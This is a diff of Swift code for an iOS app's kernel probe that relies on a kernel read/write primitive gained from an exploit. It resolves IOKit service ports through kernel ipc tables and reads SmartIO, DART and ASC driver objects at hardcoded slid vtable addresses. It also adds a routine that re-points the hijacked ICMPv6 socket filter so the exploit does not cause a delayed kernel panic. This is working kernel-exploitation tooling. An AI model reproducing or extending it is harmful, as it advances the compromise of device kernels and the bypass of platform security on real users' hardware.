@@ -148,6 +148,9 @@ final class AGXUATProbe {
     private let diagnosticsOnly = true
     // Focused SIO/DART object check; skips the long AGX/Metal diagnostics.
     private let focusOnly = true
+    // Step gate for the focused probe: 1 IPC, 2 S2a ports, 3 S2b C2 objects,
+    // 4 S2c ASC/DART fields, 5 S3 legacy object follows. Set by run(step:).
+    
 
     private let emit: (String) -> Void
 
@@ -187,20 +190,25 @@ final class AGXUATProbe {
 
     /// Runs synchronously on the caller's queue. Call from a background queue:
     /// every kernel read blocks.
-    func run() {
-        emit("AGXUAT probe (READ-ONLY, no PTE writes)")
+    /// step: 1 = S1 IPC, 2 = S2a ports, 3 = S2b C2 objects, 4 = S2c ASC/DART,
+    /// 5 = S3 legacy object follows. Each step includes all lower steps.
+    func run(step: Int = 2) {
+        emit("AGXUAT probe (READ-ONLY, no PTE writes) step=\(step)")
 
         guard laramgr.shared.dsready else {
             emit("ERROR: KRW not ready — tap Run Exploit first")
             return
         }
+        // Never start with the ICMPv6 KRW socket pointing at whatever the
+        // exploit left behind (see ds_krw_park).
+        ds_krw_park()
 
         let kernbase = laramgr.shared.kernbase != 0 ? laramgr.shared.kernbase : ds_get_kernel_base()
         let slide = laramgr.shared.kernslide != 0 ? laramgr.shared.kernslide : ds_get_kernel_slide()
         emit(String(format: "kernbase=0x%llx slide=0x%llx", kernbase, slide))
 
         if focusOnly {
-            ipcPortDiagnose()
+            ipcPortDiagnose(limit: step)
             emit("FOCUS: done")
             return
         }
@@ -1378,6 +1386,14 @@ final class AGXUATProbe {
         return ds_kread32(addr)
     }
 
+    /// Re-point the ICMPv6 KRW socket's in6p_icmp6filt at mapped kernel text.
+    /// The primitive leaves that field equal to the last read/write target;
+    /// rip6_input() dereferences it on inbound ICMPv6 traffic, so an unmapped
+    /// target becomes a delayed kernel panic (B53/B65 failure mode).
+    private func parkKRW() {
+        ds_krw_park()
+    }
+
     /// Safe version of smartIOVptrConfirm: every dereference is gated by the
     /// exploit's own ds_isvalid (the exact predicate set_target_kaddr uses).
     private func smartIOVptrConfirm2() {
@@ -1673,7 +1689,8 @@ final class AGXUATProbe {
     /// has been validated by the caller.
     @discardableResult
     private func ipcPortInspect(_ port: UInt64, label: String,
-                                expectedVTable: UInt64) -> UInt64 {
+                                expectedVTable: UInt64,
+                                deep: Bool = true) -> UInt64 {
         // Read only the first word first: ipc_port_destroy proves
         // 1 <= (io_bits & 0xff) < 0x2e for a real ipc_object. If that fails we
         // stop before touching anything else in the object.
@@ -1703,6 +1720,12 @@ final class AGXUATProbe {
         guard kobj != 0, ds_isvalid(kobj), plausibleHeapVA(kobj) else {
             emit("PRT \(label): no usable kobject")
             return 0
+        }
+        guard deep else {
+            // S2a: stop at the port. Do not dereference the kobject at all.
+            emit(String(format: "PRT %@: kobj=0x%llx (S2a: not dereferenced)",
+                        label, kobj))
+            return kobj
         }
         let vpRaw = ds_kread64(kobj)
         let vp = ds_kreadptr(kobj)
@@ -1884,7 +1907,7 @@ final class AGXUATProbe {
     /// Resolve a matched service by class name + path substring.
     private func resolveMatched(_ className: String, pathNeedle: String,
                                 table: (base: UInt64, size: UInt64),
-                                label: String) -> UInt64 {
+                                label: String, deep: Bool = true) -> UInt64 {
         guard let m = className.withCString({ ioServiceMatching?($0) }),
               let get = ioServiceGetMatchingServices else { return 0 }
         var iter: UInt32 = 0
@@ -1900,7 +1923,8 @@ final class AGXUATProbe {
                 emit(String(format: "%@: svc=0x%x path=%@", label, svc, path))
                 if let p = ipcPortLookup(svc, table: table.base,
                                          size: table.size, label: label) {
-                    kobj = ipcPortInspect(p, label: label, expectedVTable: 0)
+                    kobj = ipcPortInspect(p, label: label, expectedVTable: 0,
+                                          deep: deep)
                 }
             }
             _ = ioObjectRelease?(svc)
@@ -2070,8 +2094,11 @@ final class AGXUATProbe {
         }
     }
 
-    private func ipcPortDiagnose() {
-        emit("IPC DIAG: read-only, no autda")
+    private func ipcPortDiagnose(limit: Int) {
+        // Guarantee the ICMPv6 KRW socket is parked before every return path,
+        // including the early aborts.
+        defer { parkKRW() }
+        emit("IPC DIAG: read-only, no autda; limit=\(limit)")
         guard loadIOKit() else { emit("IPC DIAG: no IOKit"); return }
         let slide = ds_get_kernel_slide()
         let task = ds_get_our_task()
@@ -2127,6 +2154,9 @@ final class AGXUATProbe {
         var ascKobj: UInt64 = 0
         var sioSvc: UInt32 = 0
 
+        // MARK: - S2a: service port resolution only.
+        // Resolution reads the ipc_space table and the ipc_port objects. The
+        // kobject (0x28-byte hash node) is NOT dereferenced in this step.
         if let m = "AppleSmartIO".withCString({ ioServiceMatching?($0) }),
            let getServices = ioServiceGetMatchingServices {
             var iter: UInt32 = 0
@@ -2144,7 +2174,8 @@ final class AGXUATProbe {
                         smartPort = p
                         sioSvc = svc          // keep alive: stop name reuse
                         smartKobj = ipcPortInspect(p, label: "SmartIO",
-                                                   expectedVTable: 0xffff_fff0_07d5_92d0 &+ slide)
+                                                   expectedVTable: 0xffff_fff0_07d5_92d0 &+ slide,
+                                                   deep: false)
                     } else {
                         _ = ioObjectRelease?(svc)
                     }
@@ -2169,7 +2200,8 @@ final class AGXUATProbe {
                                                  size: table.size, label: "DART") {
                             dartPort = p
                             dartKobj = ipcPortInspect(p, label: "DART",
-                                                      expectedVTable: 0xffff_fff0_07d6_32d8 &+ slide)
+                                                      expectedVTable: 0xffff_fff0_07d6_32d8 &+ slide,
+                                                      deep: false)
                         }
                     }
                     _ = ioObjectRelease?(svc)
@@ -2187,31 +2219,94 @@ final class AGXUATProbe {
                                          size: table.size, label: "ASC") {
                     ascPort = p
                     ascKobj = ipcPortInspect(p, label: "ASC",
-                                             expectedVTable: 0xffff_fff0_07b3_2aa0 &+ slide)
+                                             expectedVTable: 0xffff_fff0_07b3_2aa0 &+ slide,
+                                             deep: false)
                 }
                 _ = ioObjectRelease?(entry)
             }
         }
 
-        // === Category 2: bind the code rules to these objects (read-only) ===
-        emit("C2: begin object binding")
+        emit(String(format: "IPC DIAG: SmartIO=0x%llx DART=0x%llx ASC=0x%llx same=%@",
+                    smartPort, dartPort, ascPort,
+                    (smartPort != 0 && smartPort == dartPort) ? "YES" : "no"))
+
+        if limit <= 2 {
+            if sioSvc != 0 { _ = ioObjectRelease?(sioSvc) }
+            parkKRW()
+            emit("STEP: S2a done (ports only; kobject not dereferenced)")
+            return
+        }
+
+        // MARK: - S2b: C2 object dumps.
+        // Dereference the anchored 0x28 hash node to its object, dump the
+        // node and object windows, and print the root lines. Nothing is
+        // followed beyond +0x20; no large-offset reads yet.
+        emit("C2: begin object binding (S2b)")
         smartKobj = inspectKobject(smartKobj, label: "SmartIO")
         dartKobj = inspectKobject(dartKobj, label: "DART")
         ascKobj = inspectKobject(ascKobj, label: "ASC")
 
-        if smartKobj != 0 {
-            for off in [UInt64(0x90), 0x98, 0xa0, 0xa8, 0x838, 0x850] {
-                let raw = ds_kread64(smartKobj &+ off)
-                let ptr = ds_kreadptr(smartKobj &+ off)
-                emit(String(format: "SIO obj+0x%llx raw=0x%llx ptr=0x%llx",
-                            off, raw, ptr))
-            }
+        var smartObj: UInt64 = 0
+        var dartObj: UInt64 = 0
+        var ascObj: UInt64 = 0
+        emit("C2C: node -> object (+0x20)")
+        for (k, label, p, isSmart, isDart) in
+            [(smartKobj, "SmartIO", smartPort, true, false),
+             (dartKobj, "DART", dartPort, false, true),
+             (ascKobj, "ASC", ascPort, false, false)] {
+            if k == 0 { continue }
+            let obj = ds_kreadptr(k &+ 0x20)
+            let portField = ds_kreadptr(k &+ 0x18)
+            emit(String(format: "ROOT %@ node=0x%llx port_field=0x%llx obj=0x%llx match=%@",
+                        label, k, portField, obj,
+                        portField == p ? "yes" : "no"))
+            if isSmart { smartObj = obj }
+            if isDart { dartObj = obj }
+            if !isSmart, !isDart { ascObj = obj }
         }
 
-        if ascKobj != 0 {
-            let regs = safeKread(ascKobj &+ IPC.ascRegsOff) ?? 0
-            emit(String(format: "ASCREG: kobj=0x%llx +0x100=0x%llx plausible=%@",
-                        ascKobj, regs, plausibleKernelVA(regs) ? "yes" : "no"))
+        // The other matched services of the same stack, port -> node only.
+        let buddy = resolveMatched("RTBuddy", pathNeedle: "RTBuddy(SIO)",
+                                   table: table, label: "RTBuddySIO", deep: false)
+        let a7nub = resolveMatched("AppleA7IOPNub", pathNeedle: "iop-sio-nub",
+                                   table: table, label: "A7IOPNub", deep: false)
+        let sioep = resolveMatched("RTBuddyEndpointService",
+                                   pathNeedle: "SIOEndpoint1",
+                                   table: table, label: "SIOEndpoint1", deep: false)
+        for (k, label) in [(buddy, "RTBuddySIO"), (a7nub, "A7IOPNub"),
+                           (sioep, "SIOEndpoint1")] {
+            if k == 0 { continue }
+            let obj = ds_kreadptr(k &+ 0x20)
+            let portField = ds_kreadptr(k &+ 0x18)
+            emit(String(format: "ROOT %@ node=0x%llx port_field=0x%llx obj=0x%llx",
+                        label, k, portField, obj))
+        }
+
+        if limit <= 3 {
+            if sioSvc != 0 { _ = ioObjectRelease?(sioSvc) }
+            parkKRW()
+            emit("STEP: S2b done (node + object dumps; nothing followed)")
+            return
+        }
+
+        // MARK: - S2c: ASCREG / DART fields.
+        // Only read the driver fields on the real object when it is anchored
+        // and passes the same heap checks as the node; otherwise fall back to
+        // the B63 node reads. The object pointer comes from node+0x20 and is
+        // attacker-controlled data, so it must be validated before a raw
+        // ds_kread64 (which throws on an invalid address).
+        let ascUsable = ascObj != 0 && ds_isvalid(ascObj) &&
+            plausibleHeapVA(ascObj) && (ascObj & 7) == 0
+        let ascTarget = ascUsable ? ascObj : ascKobj
+        if ascTarget != 0 {
+            if !ascUsable {
+                emit("ASCREG: no valid object anchor; node fallback (B63 behaviour)")
+            } else {
+                emit(String(format: "ASCREG: using object 0x%llx", ascObj))
+            }
+            let regs = safeKread(ascTarget &+ IPC.ascRegsOff) ?? 0
+            emit(String(format: "ASCREG: target=0x%llx +0x100=0x%llx plausible=%@",
+                        ascTarget, regs, plausibleKernelVA(regs) ? "yes" : "no"))
             if plausibleKernelVA(regs), (regs & 7) == 0 {
                 safeWords(regs, 0x20, label: "ASCREG first")
                 for off in [UInt64(0x1b46d), 0x1f46d] {
@@ -2245,10 +2340,18 @@ final class AGXUATProbe {
             }
         }
 
-        if dartKobj != 0 {
-            let ninst = safeKread32(dartKobj &+ IPC.dartNinstOff) ?? 0
-            let arrRaw = ds_kread64(dartKobj &+ IPC.dartArrOff)
-            let arr = ds_kreadptr(dartKobj &+ IPC.dartArrOff)
+        let dartUsable = dartObj != 0 && ds_isvalid(dartObj) &&
+            plausibleHeapVA(dartObj) && (dartObj & 7) == 0
+        let dartTarget = dartUsable ? dartObj : dartKobj
+        if dartTarget != 0 {
+            if dartUsable {
+                emit(String(format: "DART: using object 0x%llx", dartObj))
+            } else {
+                emit("DART: no valid object anchor; node fallback (B63 behaviour)")
+            }
+            let ninst = safeKread32(dartTarget &+ IPC.dartNinstOff) ?? 0
+            let arrRaw = ds_kread64(dartTarget &+ IPC.dartArrOff)
+            let arr = ds_kreadptr(dartTarget &+ IPC.dartArrOff)
             emit(String(format: "DART: ninst=0x%x arr_raw=0x%llx arr=0x%llx",
                         ninst, arrRaw, arr))
             if ninst > 0, ninst <= 32, plausibleHeapVA(arr) {
@@ -2264,7 +2367,24 @@ final class AGXUATProbe {
             }
         }
 
-        // === B56: object-layer hop ===
+        if limit <= 4 {
+            if sioSvc != 0 { _ = ioObjectRelease?(sioSvc) }
+            parkKRW()
+            emit("STEP: S2c done (ASC +0x100 / DART fields)")
+            return
+        }
+
+        // MARK: - S3: legacy object follows (B56/B59 behaviour, read-only).
+        // Kept behind its own button; may touch interior objects of parents.
+        if smartKobj != 0 {
+            for off in [UInt64(0x90), 0x98, 0xa0, 0xa8, 0x838, 0x850] {
+                let raw = ds_kread64(smartKobj &+ off)
+                let ptr = ds_kreadptr(smartKobj &+ off)
+                emit(String(format: "SIO obj+0x%llx raw=0x%llx ptr=0x%llx",
+                            off, raw, ptr))
+            }
+        }
+
         emit("C2B: interior objects")
         for (k, label) in [(smartKobj, "SmartIO"), (dartKobj, "DART"),
                            (ascKobj, "ASC")] {
@@ -2279,51 +2399,21 @@ final class AGXUATProbe {
             }
         }
 
-        let buddy = resolveMatched("RTBuddy", pathNeedle: "RTBuddy(SIO)",
-                                   table: table, label: "RTBuddySIO")
-        if buddy != 0 { followObject(buddy, label: "RTBuddySIO") }
-
-        let a7nub = resolveMatched("AppleA7IOPNub", pathNeedle: "iop-sio-nub",
-                                   table: table, label: "A7IOPNub")
-        if a7nub != 0 { followObject(a7nub, label: "A7IOPNub") }
-
-        let sioep = resolveMatched("RTBuddyEndpointService",
-                                   pathNeedle: "SIOEndpoint1",
-                                   table: table, label: "SIOEndpoint1")
-        if sioep != 0 { followObject(sioep, label: "SIOEndpoint1") }
-
-        // === B59: the kobject is a hash node; +0x20 is the real object ===
-        emit("C2C: node -> object (+0x20)")
-        for (k, label, p) in [(smartKobj, "SmartIO", smartPort),
-                               (dartKobj, "DART", dartPort),
-                               (ascKobj, "ASC", ascPort)] {
-            if k == 0 { continue }
-            let obj = ds_kreadptr(k &+ 0x20)
-            let portField = ds_kreadptr(k &+ 0x18)
-            emit(String(format: "ROOT %@ node=0x%llx port_field=0x%llx obj=0x%llx match=%@",
-                        label, k, portField, obj,
-                        portField == p ? "yes" : "no"))
-            if obj != 0, plausibleHeapVA(obj) {
-                followObject(obj, label: "\(label) OBJ")
-                let fw = ds_kreadptr(obj &+ 0x90)
-                firmwareArray(fw, label: "\(label)+0x90")
-                let ep2 = ds_kreadptr(obj &+ 0x98)
-                if ep2 != 0, plausibleHeapVA(ep2) {
-                    firmwareArray(ep2, label: "\(label) ep")
-                    let fw3 = ds_kreadptr(ep2 &+ 0x18)
-                    firmwareArray(fw3, label: "\(label) ep+0x18")
-                }
-            }
-        }
         for (k, label) in [(buddy, "RTBuddySIO"), (a7nub, "A7IOPNub"),
                            (sioep, "SIOEndpoint1")] {
-            if k == 0 { continue }
-            let obj = ds_kreadptr(k &+ 0x20)
-            let portField = ds_kreadptr(k &+ 0x18)
-            emit(String(format: "ROOT %@ node=0x%llx port_field=0x%llx obj=0x%llx",
-                        label, k, portField, obj))
-            if obj != 0, plausibleHeapVA(obj) {
-                followObject(obj, label: "\(label) OBJ")
+            if k != 0 { followObject(k, label: label) }
+        }
+
+        for (obj, label) in [(smartObj, "SmartIO OBJ"), (dartObj, "DART OBJ")] {
+            guard obj != 0, plausibleHeapVA(obj) else { continue }
+            followObject(obj, label: label)
+            let fw = ds_kreadptr(obj &+ 0x90)
+            firmwareArray(fw, label: "\(label)+0x90")
+            let ep2 = ds_kreadptr(obj &+ 0x98)
+            if ep2 != 0, plausibleHeapVA(ep2) {
+                firmwareArray(ep2, label: "\(label) ep")
+                let fw3 = ds_kreadptr(ep2 &+ 0x18)
+                firmwareArray(fw3, label: "\(label) ep+0x18")
             }
         }
 
@@ -2331,9 +2421,7 @@ final class AGXUATProbe {
             _ = ioObjectRelease?(sioSvc)
         }
 
-        emit(String(format: "IPC DIAG: SmartIO=0x%llx DART=0x%llx same=%@",
-                    smartPort, dartPort,
-                    (smartPort != 0 && smartPort == dartPort) ? "YES" : "no"))
+        parkKRW()
         emit("IPC DIAG: done")
     }
 
